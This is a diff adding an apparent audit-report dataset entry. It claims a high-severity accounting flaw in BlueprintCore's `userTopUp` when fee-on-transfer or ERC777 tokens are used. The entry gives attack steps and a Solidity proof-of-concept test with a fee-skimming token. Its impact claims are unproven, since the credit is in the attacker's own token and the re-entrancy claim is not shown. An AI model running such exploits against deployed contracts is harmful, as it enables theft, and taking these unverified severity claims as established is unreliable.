@@ -1,0 +1,43 @@
+{
+ "report_id": "9020",
+ "claimed_severity": "High",
+ "title": "Fee-on-transfer / ERC777 hook tokens silently break `userTopUp` accounting in `BlueprintCore`, letting attackers inflate `userTopUpMp` credit for free",
+ "target_contracts": [
+  "BlueprintCore",
+  "Payment"
+ ],
+ "target_functions": [
+  "userTopUp",
+  "payWithERC20",
+  "updateWorkerDeploymentConfigCommon"
+ ],
+ "preconditions": [
+  "feeCollectionWalletAddress is set",
+  "attacker holds a balance of the malicious token and has approved BlueprintV5 for at least the requested amount",
+  "userTopUpMp is the accounting source of truth for user credit balances",
+  "no token allow-listing is enforced; paymentAddressEnableMp is an arbitrary address=>bool mapping"
+ ],
+ "attacker_capabilities": [
+  "any EOA able to deploy or acquire an ERC777 or fee-on-transfer ERC20 token",
+  "able to call userTopUp with an arbitrary token address",
+  "able to approve the protocol contract for token spending"
+ ],
+ "attack_steps": [
+  "Attacker deploys a FeeToken ERC20 that skims a fee on transferFrom and/or implements an ERC777 tokensToSend hook.",
+  "Attacker mints themselves 1_000_000e18 tokens and approves the blueprint contract for type(uint256).max.",
+  "Attacker calls blueprint.userTopUp(feeToken, 1_000_000e18).",
+  "payWithERC20 executes safeTransferFrom; only 900_000e18 reaches feeCollectionWalletAddress.",
+  "userTopUpMp[attacker][feeToken] is incremented by the full 1_000_000e18 regardless.",
+  "Attacker repeats the call, or uses the ERC777 tokensToSend hook to re-enter userTopUp before the accounting write, compounding the discrepancy."
+ ],
+ "claimed_impact": "The protocol credits userTopUpMp with the full requested amount while receiving less (or, via ERC777 re-entrancy, double-crediting within one transaction), inflating fee accounting relative to funds actually collected and letting the attacker obtain credit at a discount.",
+ "impact_type": "accounting",
+ "has_coded_poc": true,
+ "coded_poc": "// test/FeeTokenPoC.t.sol\npragma solidity ^0.8.26;\n\nimport {BlueprintTest} from \"./BlueprintV5.t.sol\";\nimport {MockERC20} from \"./MockERC20.sol\";\n\ncontract FeeToken is MockERC20 {\n    function transferFrom(address sender, address recipient, uint256 amount) public override returns (bool) {\n        uint256 fee = amount / 10;\n        _transfer(sender, recipient, amount - fee);\n        _transfer(sender, address(0xdead), fee);\n        return true;\n    }\n}\n\ncontract FeeTokenPoC is BlueprintTest {\n    function test_userTopUp_credits_full_amount_for_fee_token() public {\n        FeeToken feeToken = new FeeToken();\n        feeToken.mint(address(this), 1_000_000e18);\n        feeToken.approve(address(blueprint), type(uint256).max);\n\n        // Attacker supplies an arbitrary ERC20; no allow-listing needed.\n        blueprint.userTopUp(address(feeToken), 1_000_000e18);\n\n        uint256 credited = blueprint.userTopUpMp(address(this), address(feeToken));\n        uint256 received = feeToken.balanceOf(address(0x7D8be0Dd8915E3511fFDDABDD631812be824f578));\n\n        assertEq(credited, 1_000_000e18);\n        assertLt(received, credited); // protocol received less than it credited\n    }\n}",
+ "report_functions": [
+  "payWithERC20",
+  "setFeeCollectionWalletAddress",
+  "updateWorkerDeploymentConfigCommon",
+  "userTopUp"
+ ]
+}
